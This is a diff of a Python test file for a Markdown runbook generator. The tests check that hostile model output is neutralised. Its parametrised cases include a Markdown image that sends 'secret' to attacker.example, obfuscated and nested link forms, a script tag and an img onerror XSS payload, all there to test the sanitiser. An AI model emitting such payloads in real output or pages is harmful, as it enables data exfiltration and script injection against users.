@@ -138,6 +138,15 @@ def test_write_runbook_returns_the_models_title_and_the_rendered_markdown():
     ]
 
 
+def test_title_stays_plain_text_and_is_escaped_only_inside_the_markdown():
+    llm = FakeLLM(make_runbook_output(title="Runbook [P1]: orders-api *outage*"))
+
+    runbook = write_runbook([make_issue()], [make_remediation()], llm, source_name="app.log")
+
+    assert runbook.title == "Runbook [P1]: orders-api *outage*"
+    assert runbook.markdown.startswith("# Runbook \\[P1\\]: orders-api \\*outage\\*\n")
+
+
 def test_no_issues_gives_a_fixed_runbook_without_an_llm_call():
     llm = FakeLLM()  # any call would fail the test
 
@@ -269,19 +278,22 @@ def test_image_link_script_and_html_from_the_llm_are_neutralised():
 @pytest.mark.parametrize(
     "attack",
     [
-        "See ![chart](https://attacker.example/p.png?d=secret)",  # an image loads a remote URL
-        "See [the guide](https://attacker.example/guide)",  # a link hides where it goes
-        "See ![a [b] c](https://attacker.example/p.png)",  # image with brackets in its text
-        "See [click [here] now](https://attacker.example)",  # link with brackets in its text
-        "See ![x][](y)(https://attacker.example/p.png)",  # image put together from pieces
-        "See [[a](b)](https://attacker.example)",  # link that is left after one clean-up
-        "See ![x][ref] and [ref]: https://attacker.example/p.png",  # reference-style image
-        "Add <script>alert(1)</script> here",
-        "Add <img src=x onerror=alert(1)> here",
-        'Add <a href="https://attacker.example">a link</a> here',
-        "``` and ~~~ start a code block",
-        "# a heading, - a list item, 1. a numbered item, > a quote",
-        "Use `code`, **bold** and ~~struck~~ words",
+        # An image makes the browser contact a remote server; a link hides where it goes.
+        pytest.param("See ![chart](https://attacker.example/p.png?d=secret)", id="image"),
+        pytest.param("See [the guide](https://attacker.example/guide)", id="link"),
+        # Forms that a simple "remove [text](url)" clean-up does not catch.
+        pytest.param("See ![a [b] c](https://attacker.example/p.png)", id="image, nested text"),
+        pytest.param("See [click [here] now](https://attacker.example)", id="link, nested text"),
+        pytest.param("See ![x][](y)(https://attacker.example/p.png)", id="image made of pieces"),
+        pytest.param("See [[a](b)](https://attacker.example)", id="link left after one clean-up"),
+        pytest.param("See ![x][ref] and [ref]: https://attacker.example/p.png", id="reference"),
+        pytest.param("Add <script>alert(1)</script> here", id="script tag"),
+        pytest.param("Add <img src=x onerror=alert(1)> here", id="html image"),
+        pytest.param('Add <a href="https://attacker.example">a link</a> here', id="html link"),
+        # Text that would change the structure or the look of the checklist.
+        pytest.param("``` and ~~~ start a code block", id="code fences"),
+        pytest.param("# a heading, - a list item, 1. a numbered item, > a quote", id="blocks"),
+        pytest.param("Use `code`, **bold** and ~~struck~~ words", id="inline formatting"),
     ],
 )
 def test_a_parser_finds_no_link_image_html_or_new_structure_in_hostile_text(attack):
@@ -345,11 +357,12 @@ def test_random_mixes_of_markdown_symbols_never_change_the_document():
     for _ in range(300):
         # The final "x" makes sure some text is left after the clean-up.
         text = "".join(randomness.choices(pieces, k=randomness.randint(1, 7))) + "x"
-        tokens = parse(render_with(text))
+        markdown = render_with(text)
+        kinds = [token.type for token in parse(markdown)]
 
-        assert DANGEROUS_TOKENS.isdisjoint(token.type for token in tokens), text
-        assert [token.type for token in tokens].count("code_inline") == 1, text  # the file name
-        assert layout(render_with(text)) == harmless_layout, text
+        assert DANGEROUS_TOKENS.isdisjoint(kinds), text
+        assert kinds.count("code_inline") == 1, text  # only the file name is inline code
+        assert layout(markdown) == harmless_layout, text
 
 
 # --- The file name chosen by the user -------------------------------------------
